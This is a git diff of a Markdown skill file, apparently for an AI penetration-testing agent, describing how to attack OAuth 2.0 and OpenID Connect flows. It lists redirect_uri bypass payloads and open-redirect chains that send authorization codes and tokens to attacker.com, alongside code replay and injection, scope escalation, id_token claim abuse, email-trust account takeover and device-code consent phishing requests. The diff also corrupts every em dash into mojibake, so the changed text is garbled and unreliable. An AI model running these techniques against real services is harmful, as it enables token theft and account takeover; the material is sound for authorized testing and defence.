@@ -1,13 +1,14 @@
----
+﻿---
 name: attacking-oauth-oidc
-description: Attack OAuth 2.0 and OpenID Connect flows — enumerate endpoints from the OIDC discovery document, break redirect_uri validation with path traversal, open-redirect chaining, subdomain and regex weakness, and %2F/@ parser tricks, exploit missing state (callback CSRF) and absent or downgraded PKCE, steal codes and tokens via open redirectors and referer leakage, replay and inject authorization codes across clients, escalate scope and bypass consent, confuse access_token with id_token, and take over accounts through "Sign in with X" email trust and device-code consent phishing. Use when you see /authorize, /oauth/token, response_type, redirect_uri, client_id, code= or state= parameters, a "Sign in with Google/Microsoft/GitHub" button, or an OIDC discovery document at /.well-known/openid-configuration.
+cwe: [CWE-287]
+description: Attack OAuth 2.0 and OpenID Connect flows â€” enumerate endpoints from the OIDC discovery document, break redirect_uri validation with path traversal, open-redirect chaining, subdomain and regex weakness, and %2F/@ parser tricks, exploit missing state (callback CSRF) and absent or downgraded PKCE, steal codes and tokens via open redirectors and referer leakage, replay and inject authorization codes across clients, escalate scope and bypass consent, confuse access_token with id_token, and take over accounts through "Sign in with X" email trust and device-code consent phishing. Use when you see /authorize, /oauth/token, response_type, redirect_uri, client_id, code= or state= parameters, a "Sign in with Google/Microsoft/GitHub" button, or an OIDC discovery document at /.well-known/openid-configuration.
 verified: 2026-07-26
 ---
 
 # Attacking OAuth and OIDC
 
 OAuth is a delegation protocol whose security lives entirely in parameters the
-browser forwards — `redirect_uri`, `state`, and `scope` — so most breaks are the
+browser forwards â€” `redirect_uri`, `state`, and `scope` â€” so most breaks are the
 authorization server or the client trusting one of those a little too much. The
 token is the prize; the flow is the attack surface. Follow the redirect that
 carries the code, and you follow the credential.
@@ -30,19 +31,19 @@ Only against systems you are authorized to test.
 ## When NOT to Use
 
 - **Forging, cracking, or tampering with the issued token itself** (alg confusion,
-  `kid` injection, weak HMAC secret, `none`) — use `attacking-jwt`
-- **General web application testing** unrelated to the auth flow — use
+  `kid` injection, weak HMAC secret, `none`) â€” use `attacking-jwt`
+- **General web application testing** unrelated to the auth flow â€” use
   `testing-web-applications`
-- **The resource API after you already hold a valid access token** — use
+- **The resource API after you already hold a valid access token** â€” use
   `testing-apis`
 - **Entra/Azure AD tenant consent, app registration abuse, and multi-tenant app
-  attacks specifically** — use `attacking-entra-id`
-- **The human side — running consent-phishing or illicit-grant campaigns at
-  scale against real users** — use `performing-social-engineering`
+  attacks specifically** â€” use `attacking-entra-id`
+- **The human side â€” running consent-phishing or illicit-grant campaigns at
+  scale against real users** â€” use `performing-social-engineering`
 
 ## Enumerate the Server: Discovery Document First
 
-The OIDC discovery document hands you the entire attack map — every endpoint, the
+The OIDC discovery document hands you the entire attack map â€” every endpoint, the
 supported flows, and the key set.
 
 ```bash
@@ -55,14 +56,14 @@ curl -s https://target/.well-known/openid-configuration | jq .
 
 Read these fields specifically:
 
-- `authorization_endpoint`, `token_endpoint`, `userinfo_endpoint` — the flow
-- `jwks_uri` — the keys that validate `id_token`s (feeds `attacking-jwt`)
-- `response_types_supported` — is `token` or `id_token token` (implicit)
+- `authorization_endpoint`, `token_endpoint`, `userinfo_endpoint` â€” the flow
+- `jwks_uri` â€” the keys that validate `id_token`s (feeds `attacking-jwt`)
+- `response_types_supported` â€” is `token` or `id_token token` (implicit)
   allowed? Is `code` the only option, or can you downgrade?
-- `grant_types_supported` — is `implicit`, `password`, or
+- `grant_types_supported` â€” is `implicit`, `password`, or
   `urn:ietf:params:oauth:grant-type:device_code` present?
-- `code_challenge_methods_supported` — if absent, PKCE may not be enforced
-- `scopes_supported`, `claims_supported` — the escalation menu
+- `code_challenge_methods_supported` â€” if absent, PKCE may not be enforced
+- `scopes_supported`, `claims_supported` â€” the escalation menu
 
 Pull the client bundle too: SPA JavaScript almost always inlines the
 `client_id`, the configured `redirect_uri`, and the scope list.
@@ -71,7 +72,7 @@ Pull the client bundle too: SPA JavaScript almost always inlines the
 
 Everything hinges on where the authorization server is willing to send the code.
 If you can make it send the code to a host you control, the flow is over. Work
-through the validation weaknesses — a permissive registration or a prefix/substring
+through the validation weaknesses â€” a permissive registration or a prefix/substring
 match instead of an exact match is the standard finding.
 
 ```
@@ -87,7 +88,7 @@ Subdomain / domain-suffix weakness (regex or "endswith" match)
   https://app.example.com.attacker.com/callback
   https://appXexample.com/callback                    (unescaped . in regex)
 
-Parser confusion — validator and browser disagree on the host
+Parser confusion â€” validator and browser disagree on the host
   https://attacker.com\@app.example.com/callback
   https://app.example.com@attacker.com/callback
   https://attacker.com%2F@app.example.com/
@@ -116,8 +117,8 @@ Host: login.target
 ```
 
 If that returns a code to `attacker.com`, you exchange it (or the victim's
-browser delivers theirs). Also test **each place `redirect_uri` is read** — the
-authorize request, the token exchange, and any stored per-client default — because
+browser delivers theirs). Also test **each place `redirect_uri` is read** â€” the
+authorize request, the token exchange, and any stored per-client default â€” because
 some servers validate strictly at `/authorize` and loosely at `/token`, or vice
 versa.
 
@@ -125,8 +126,8 @@ versa.
 
 When `redirect_uri` must stay on the real domain, an open redirect *on that
 domain* becomes the exfiltration path: the server sends the code to the
-allow-listed host, which 302s it — and the `code` in the query string, or the
-whole fragment — onward to you.
+allow-listed host, which 302s it â€” and the `code` in the query string, or the
+whole fragment â€” onward to you.
 
 ```
 redirect_uri=https://app.example.com/redirect?next=https://attacker.com/
@@ -142,7 +143,7 @@ on your own domain is still not safe.
 
 `state` is OAuth's CSRF token. If it is absent, static, predictable, or not
 verified on return, an attacker stitches **their** authorization code onto the
-**victim's** session — the login-CSRF / account-injection attack.
+**victim's** session â€” the login-CSRF / account-injection attack.
 
 ```
 1. Attacker starts the flow, captures their own code but does NOT complete it.
@@ -154,7 +155,7 @@ verified on return, an attacker stitches **their** authorization code onto the
 
 Test: remove `state` entirely, replay a `state` from a previous flow, and change
 one character of the returned `state`. If the callback still completes, it is not
-being verified. `nonce` gets the same treatment in OIDC — its job is replay
+being verified. `nonce` gets the same treatment in OIDC â€” its job is replay
 protection on the `id_token`.
 
 ## PKCE: Absence and Downgrade
@@ -189,7 +190,7 @@ GET /authorize?response_type=token&client_id=...&redirect_uri=https://app.exampl
 ```
 
 Force implicit even where code flow is expected (`response_type=token`), and pair
-it with a redirect_uri or open-redirect weakness — the fragment rides along and
+it with a redirect_uri or open-redirect weakness â€” the fragment rides along and
 the token exfiltrates. Prefer reporting a downgrade-to-implicit as high severity:
 it turns a fragment into a bearer credential in the URL bar.
 
@@ -198,12 +199,12 @@ it turns a fragment into a bearer credential in the URL bar.
 The authorization code is single-use and client-bound in a correct
 implementation. Test all three properties.
 
-- **Replay** — redeem the same `code` twice at `/token`. The second attempt must
+- **Replay** â€” redeem the same `code` twice at `/token`. The second attempt must
   fail; a token on the second try means codes are not invalidated.
-- **Injection** — inject a code obtained in your own session into the victim's
+- **Injection** â€” inject a code obtained in your own session into the victim's
   callback (the `state`-less attack above), or inject the victim's leaked code
   into your session to log in as them.
-- **Cross-client substitution** — obtain a code issued for `client_id=A` and
+- **Cross-client substitution** â€” obtain a code issued for `client_id=A` and
   redeem it at `/token` with `client_id=B` (both apps on the same authorization
   server). If the server does not bind the code to the issuing client, a code
   minted for a low-value app buys tokens for a high-value one.
@@ -221,7 +222,7 @@ grant_type=authorization_code&code=VICTIM_OR_OTHER_CLIENT_CODE
 ## Scope Escalation and Consent Bypass
 
 Add scopes to the authorize request and see whether the server grants them
-without a fresh consent prompt — especially on **re-authorization**, where many
+without a fresh consent prompt â€” especially on **re-authorization**, where many
 servers skip consent for an already-authorized client and silently attach the
 new scopes.
 
@@ -233,7 +234,7 @@ scope=openid email profile offline_access admin read:all
 Check: does `offline_access` (a long-lived refresh token) get granted silently?
 Are scopes the client never requested honored if you inject them? Does the
 returned token's actual scope exceed what was consented? Downgrade attacks matter
-too — a first authorization with narrow scope, then a silent re-auth widening it.
+too â€” a first authorization with narrow scope, then a silent re-auth widening it.
 
 ## response_mode / response_type Confusion
 
@@ -256,8 +257,8 @@ authentication for the client. Backends routinely confuse them.
 
 - A resource server that accepts an **`id_token`** as a bearer token (because
   both are JWTs) trusts a token the client should never present to it.
-- A client that authenticates a session from an **`access_token`** — an opaque or
-  loosely-validated string — instead of a properly validated `id_token` can be
+- A client that authenticates a session from an **`access_token`** â€” an opaque or
+  loosely-validated string â€” instead of a properly validated `id_token` can be
   fed a token minted for a different audience.
 - The token endpoint returns both; try each at every consumer and watch which are
   accepted where they should not be.
@@ -267,16 +268,16 @@ authentication for the client. Backends routinely confuse them.
 The client must validate the `id_token` signature against `jwks_uri` **and** the
 claims. Missing claim checks are the account-takeover path.
 
-- **`iss`** not checked — a token from a different (attacker-controlled) issuer is
+- **`iss`** not checked â€” a token from a different (attacker-controlled) issuer is
   accepted.
-- **`aud`** not checked — a token minted for *another client* on the same IdP
+- **`aud`** not checked â€” a token minted for *another client* on the same IdP
   (Google, Microsoft) is replayed here. This is the classic multi-tenant/social
   IdP takeover.
 - **`azp`** (authorized party) ignored on multi-audience tokens.
-- **`exp` / `nonce`** not enforced — replay of an old or captured token.
+- **`exp` / `nonce`** not enforced â€” replay of an old or captured token.
 
-The signature-side attacks — `alg:none`, `alg` HS256/RS256 confusion, `kid`
-injection, `jku`/`x5u` pointing at attacker keys — are in **`attacking-jwt`**.
+The signature-side attacks â€” `alg:none`, `alg` HS256/RS256 confusion, `kid`
+injection, `jku`/`x5u` pointing at attacker keys â€” are in **`attacking-jwt`**.
 Fetch `jwks_uri` from discovery and hand it off there.
 
 ## "Sign in with X" Account Takeover via Email Trust
@@ -285,11 +286,11 @@ The highest-yield federation bug: a client that links or creates accounts by the
 **email** claim, trusting it as a verified unique key.
 
 - Provider returns `email` without `email_verified`, or the client ignores
-  `email_verified` — sign up at an IdP with the victim's email (unverified) and
+  `email_verified` â€” sign up at an IdP with the victim's email (unverified) and
   the client links you to their account.
-- The client matches an existing local account by email and federates it — pre-hijack
+- The client matches an existing local account by email and federates it â€” pre-hijack
   or takeover by registering the same email at a permissive provider.
-- Multiple IdP buttons ("Google" and "GitHub") both keyed on email — log in via
+- Multiple IdP buttons ("Google" and "GitHub") both keyed on email â€” log in via
   the provider where you can control an unverified email matching the victim.
 
 Always inspect the `userinfo` / `id_token` claims actually returned and whether
@@ -300,7 +301,7 @@ Always inspect the `userinfo` / `id_token` claims actually returned and whether
 The device authorization grant (`urn:ietf:params:oauth:grant-type:device_code`)
 and the plain consent screen are the phishing surface: the attacker starts a
 flow, gets a `user_code` / verification URL, and induces the victim to approve
-it — yielding tokens to the attacker with no fake login page.
+it â€” yielding tokens to the attacker with no fake login page.
 
 ```
 POST /oauth/device/code   client_id=REAL_CLIENT_ID&scope=openid%20offline_access
@@ -310,7 +311,7 @@ POST /oauth/token   grant_type=...device_code&device_code=...&client_id=...
 # attacker polls and receives access + refresh tokens
 ```
 
-The victim sees the genuine provider consent page — that is what makes it
+The victim sees the genuine provider consent page â€” that is what makes it
 effective. Running this against real users at scale is a
 `performing-social-engineering` engagement; for Entra-specific illicit consent
 grants (malicious multi-tenant apps), use `attacking-entra-id`.
@@ -320,7 +321,7 @@ grants (malicious multi-tenant apps), use `attacking-entra-id`.
 - *"redirect_uri is validated against an allow-list."* Exact match or prefix?
   Test traversal, subdomain suffix, `@`/`%2F`/`#` parser tricks, and an open
   redirector *on* the allow-listed host.
-- *"We use the authorization code flow, not implicit — it's safe."* Codes leak,
+- *"We use the authorization code flow, not implicit â€” it's safe."* Codes leak,
   replay, and cross clients. And check whether `response_type=token` still works.
 - *"state is optional; the SDK handles CSRF."* Remove it and see. A callback that
   completes without a verified `state` is account-injectable.
@@ -328,7 +329,7 @@ grants (malicious multi-tenant apps), use `attacking-entra-id`.
   wrong verifier, downgrade to `plain`.
 - *"It's a JWT from Google, so it's trusted."* Trusted for which `aud`? A token
   minted for another client is a takeover if you don't check the audience.
-- *"We match users by email — email is unique."* Only if `email_verified` is
+- *"We match users by email â€” email is unique."* Only if `email_verified` is
   present and enforced. Unverified email is attacker-chosen.
 - *"The consent screen is the real provider's, so it's legitimate."* Device-code
   and illicit-grant phishing rely on exactly that genuine screen.
@@ -337,14 +338,14 @@ grants (malicious multi-tenant apps), use `attacking-entra-id`.
 
 ## ATT&CK Coverage
 
-_Generated from `secskills-core/ttp-index.json` — edit that file, then run
+_Generated from `secskills-core/ttp-index.json` â€” edit that file, then run
 `python3 scripts/sync_attack.py --write`. Re-verify IDs against the
 current ATT&CK release before citing them in a report._
 
 **Credential Access** (TA0006)
 
-- [T1528](https://attack.mitre.org/techniques/T1528/) Steal Application Access Token — see also `testing-apis`, `exploiting-cloud-platforms`, `attacking-entra-id`
-- [T1606](https://attack.mitre.org/techniques/T1606/) Forge Web Credentials — see also `attacking-jwt`
+- [T1528](https://attack.mitre.org/techniques/T1528/) Steal Application Access Token â€” see also `testing-apis`, `exploiting-cloud-platforms`, `attacking-entra-id`
+- [T1606](https://attack.mitre.org/techniques/T1606/) Forge Web Credentials â€” see also `attacking-jwt`
 
 Detection content for any of these: `engineering-detections`. Proactive search: `hunting-threats`. Post-compromise: `responding-to-incidents`.
 
@@ -352,15 +353,15 @@ Detection content for any of these: `engineering-detections`. Proactive search: 
 
 ## References
 
-- `attacking-jwt` — forging, cracking, and validation-bypassing the `id_token` /
+- `attacking-jwt` â€” forging, cracking, and validation-bypassing the `id_token` /
   `access_token` once you have it (alg confusion, `kid`, `jku`, weak secret)
-- `testing-web-applications` — the app surrounding the login flow
-- `testing-apis` — exercising the resource server once you hold a token
-- `attacking-entra-id` — Entra/Azure tenant consent, app registration, and
+- `testing-web-applications` â€” the app surrounding the login flow
+- `testing-apis` â€” exercising the resource server once you hold a token
+- `attacking-entra-id` â€” Entra/Azure tenant consent, app registration, and
   multi-tenant illicit-grant abuse
-- `reporting-security-findings` — severity for redirect_uri, state, and
+- `reporting-security-findings` â€” severity for redirect_uri, state, and
   account-takeover findings
 - Burp Suite (Repeater for authorize/token requests, browser proxy for the full
-  redirect chain); the OAuth-focused Burp extensions — EsPReSSO and the JWT
+  redirect chain); the OAuth-focused Burp extensions â€” EsPReSSO and the JWT
   editors for decoding front-channel tokens; mitmproxy for capturing the fragment
   and cross-origin `postMessage` traffic that Burp's HTTP history misses
